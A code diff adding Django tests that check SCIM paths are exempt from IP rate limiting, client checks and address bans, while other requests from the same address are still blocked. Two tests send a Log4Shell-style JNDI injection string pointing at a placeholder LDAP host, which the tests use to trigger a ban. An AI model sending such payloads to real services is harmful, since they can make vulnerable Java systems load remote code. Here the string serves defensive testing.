@@ -161,6 +161,29 @@ class Test_RequestRateLimit(TestCase):
         self.assertEqual(statuses, [200] * (LIMIT + 2))
         self.assertEqual(RequestRateTracker().get_counts(VISITOR), {})
 
+    @override_settings(IP_RATE_LIMITING_ANONYMOUS_ENABLED=True)
+    def test_scim_requests_alone_are_left_out_of_the_count_and_the_client_check(self):
+        """SCIM requests (apps/team/scim.py), by their path prefix alone; the same address's other requests are
+        counted, limited and checked as before."""
+        scim = self._statuses(
+            lambda: self.client.get("/scim/v2/Users", HTTP_X_FORWARDED_FOR=VISITOR), LIMIT + 2
+        )
+        no_agent = Client().get("/scim/v2/Users", HTTP_X_FORWARDED_FOR=VISITOR)
+
+        self.assertEqual(scim, [401] * (LIMIT + 2))
+        self.assertEqual((no_agent.status_code, no_agent["Content-Type"]), (401, "application/scim+json"))
+        self.assertEqual(RequestRateTracker().get_counts(VISITOR), {})
+
+        self.assertEqual(self._statuses(self._front_page, LIMIT), [200] * LIMIT)
+        self.assertEqual(self._front_page().status_code, 429)
+        self.assertNotEqual(RequestRateTracker().get_counts(VISITOR), {})
+        for path in ("/", "/scim/Users", "/scim/v2"):
+            with self.subTest(path=path):
+                refused = Client().get(
+                    path, HTTP_HOST="www.newsblur.com", HTTP_X_FORWARDED_FOR=ANOTHER_VISITOR
+                )
+                self.assertEqual((refused.status_code, refused["Content-Type"]), (403, "text/json"))
+
     # --- what staff can look up afterwards -----------------------------------
 
     def test_requests_are_counted_by_address_and_kind(self):
@@ -203,6 +226,20 @@ class Test_BannedAddress(TestCase):
         return self.client.get(
             reverse("index"), query, HTTP_HOST="www.newsblur.com", HTTP_X_FORWARDED_FOR=address
         )
+
+    def test_scim_requests_alone_are_left_out_of_the_ban_check(self):
+        """SCIM requests (apps/team/scim.py), by their path prefix alone; the same address's other requests are
+        checked as before."""
+        self.assertEqual(self._front_page(self.SENDER, q="${jndi:ldap://example.test/a}").status_code, 403)
+
+        for path in ("/", "/scim/Users", "/scim/v2"):
+            with self.subTest(path=path):
+                refused = self.client.get(
+                    path, HTTP_HOST="www.newsblur.com", HTTP_X_FORWARDED_FOR=self.SENDER
+                )
+                self.assertEqual(refused.status_code, 403)
+        scim = self.client.get("/scim/v2/Users", HTTP_X_FORWARDED_FOR=self.SENDER)
+        self.assertEqual((scim.status_code, scim["Content-Type"]), (401, "application/scim+json"))
 
     def test_a_ban_follows_the_sender_and_not_the_address_it_supplied(self):
         attack = self._front_page("%s, %s" % (self.SUPPLIED, self.SENDER), q="${jndi:ldap://example.test/a}")
